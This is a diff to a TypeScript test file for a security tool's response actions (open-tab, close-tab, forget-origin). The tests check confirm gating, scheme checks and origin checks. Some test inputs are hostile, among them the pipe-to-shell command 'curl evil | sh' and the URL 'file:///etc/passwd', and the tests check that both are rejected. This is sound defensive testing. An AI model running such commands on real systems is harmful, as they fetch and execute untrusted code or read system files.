@@ -18,6 +18,7 @@ import {
   radiusDigest,
   runAction as runActionConfirmed,
   sameAction,
+  type GuardBrowser,
   type ResponseActionDeps,
   type ResponseActions,
 } from './actions';
@@ -815,6 +816,104 @@ describe('copy-fix-command (Phase 122 Theme D)', () => {
     const actions = createResponseActions(deps({ copyText }));
     expect(await runActionConfirmed(ledger, actions, finding.id, { id: 'copy-fix-command', command: 'curl evil | sh' })).toMatchObject({ ok: false });
     expect(copyText).not.toHaveBeenCalled();
+  });
+});
+
+describe('open-tab, close-tab and forget-origin (Phase 122 Theme E)', () => {
+  const ORIGIN = 'https://captcha-verify.example';
+  const site = () =>
+    record({
+      category: 'site',
+      remediation: [
+        { id: 'open-tab', url: ORIGIN },
+        { id: 'close-tab', tabId: 'tab-7' },
+        { id: 'forget-origin', origin: ORIGIN },
+      ],
+    });
+  const browser = (over: Partial<GuardBrowser> = {}): GuardBrowser => ({
+    openTab: vi.fn(async () => true),
+    hasTab: vi.fn((id: string) => id === 'tab-7'),
+    closeTab: vi.fn(async () => true),
+    forgetOrigin: vi.fn(async () => true),
+    ...over,
+  });
+
+  it('are unavailable where the app has no embedded browser', async () => {
+    const finding = await site();
+    const actions = createResponseActions(deps());
+    for (const id of ['open-tab', 'close-tab', 'forget-origin']) expect(actions.unavailable()).toHaveProperty(id);
+    const result = await runAction(ledger, actions, finding.id, { id: 'open-tab', url: ORIGIN });
+    expect(result).toMatchObject({ ok: true, value: { unavailable: { reason: expect.any(String) } } });
+  });
+
+  it('open-tab opens the site behind the confirm and leaves the status', async () => {
+    const finding = await site();
+    const b = browser();
+    const actions = createResponseActions(deps({ browser: b }));
+    expect(actions.unavailable()).not.toHaveProperty('open-tab');
+    const action = { id: 'open-tab', url: ORIGIN } as const;
+    const preview = await previewAction(ledger, actions, finding.id, action);
+    expect(preview).toMatchObject({ ok: true, value: { actionId: 'open-tab', confirm: true } });
+    expect(b.openTab).not.toHaveBeenCalled();
+    expect(await runAction(ledger, actions, finding.id, action, digestOf(preview))).toMatchObject({ ok: true, value: { actionId: 'open-tab' } });
+    expect(b.openTab).toHaveBeenCalledWith(`${ORIGIN}/`);
+    expect((await ledger.get(finding.id))?.status).toBe('open');
+  });
+
+  it('open-tab refuses a scheme other than http and https', async () => {
+    const odd = await record({ category: 'site', remediation: [{ id: 'open-tab', url: 'file:///etc/passwd' }] });
+    const b = browser();
+    const actions = createResponseActions(deps({ browser: b }));
+    expect(await runAction(ledger, actions, odd.id, { id: 'open-tab', url: 'file:///etc/passwd' })).toMatchObject({ ok: false });
+    expect(b.openTab).not.toHaveBeenCalled();
+  });
+
+  it('close-tab closes the named tab behind the confirm, and refuses one that is gone', async () => {
+    const finding = await site();
+    const b = browser();
+    const actions = createResponseActions(deps({ browser: b }));
+    const action = { id: 'close-tab', tabId: 'tab-7' } as const;
+    const preview = await previewAction(ledger, actions, finding.id, action);
+    expect(preview).toMatchObject({ ok: true, value: { actionId: 'close-tab', confirm: true } });
+    expect(await runAction(ledger, actions, finding.id, action, digestOf(preview))).toMatchObject({ ok: true });
+    expect(b.closeTab).toHaveBeenCalledWith('tab-7');
+
+    const gone = createResponseActions(deps({ browser: browser({ hasTab: () => false }) }));
+    expect(await previewAction(ledger, gone, finding.id, action)).toMatchObject({ ok: false });
+  });
+
+  it('forget-origin is destructive: it needs the confirm digest and clears only that origin', async () => {
+    const finding = await site();
+    const b = browser();
+    const actions = createResponseActions(deps({ browser: b }));
+    const action = { id: 'forget-origin', origin: ORIGIN } as const;
+    const preview = await previewAction(ledger, actions, finding.id, action);
+    expect(preview).toMatchObject({ ok: true, value: { actionId: 'forget-origin', confirm: true, dies: [expect.stringContaining(ORIGIN)] } });
+    // No digest, no clear.
+    expect(await runActionConfirmed(ledger, actions, finding.id, action, undefined)).toMatchObject({ ok: false });
+    expect(b.forgetOrigin).not.toHaveBeenCalled();
+    expect(await runAction(ledger, actions, finding.id, action, digestOf(preview))).toMatchObject({ ok: true, value: { actionId: 'forget-origin' } });
+    expect(b.forgetOrigin).toHaveBeenCalledWith(ORIGIN);
+  });
+
+  it('forget-origin refuses a value that is not a bare web origin, and records a failed clear', async () => {
+    const bad = await record({ category: 'site', remediation: [{ id: 'forget-origin', origin: `${ORIGIN}/login?x=1` }] });
+    const b = browser({ forgetOrigin: vi.fn(async () => false) });
+    const actions = createResponseActions(deps({ browser: b }));
+    expect(await runAction(ledger, actions, bad.id, { id: 'forget-origin', origin: `${ORIGIN}/login?x=1` })).toMatchObject({ ok: false });
+    expect(b.forgetOrigin).not.toHaveBeenCalled();
+    const finding = await site();
+    const action = { id: 'forget-origin', origin: ORIGIN } as const;
+    const preview = await previewAction(ledger, actions, finding.id, action);
+    expect(await runAction(ledger, actions, finding.id, action, digestOf(preview))).toMatchObject({ ok: false });
+  });
+
+  it('refuses an origin the finding does not carry', async () => {
+    const finding = await site();
+    const b = browser();
+    const actions = createResponseActions(deps({ browser: b }));
+    expect(await runAction(ledger, actions, finding.id, { id: 'forget-origin', origin: 'https://github.com' })).toMatchObject({ ok: false });
+    expect(b.forgetOrigin).not.toHaveBeenCalled();
   });
 });
 
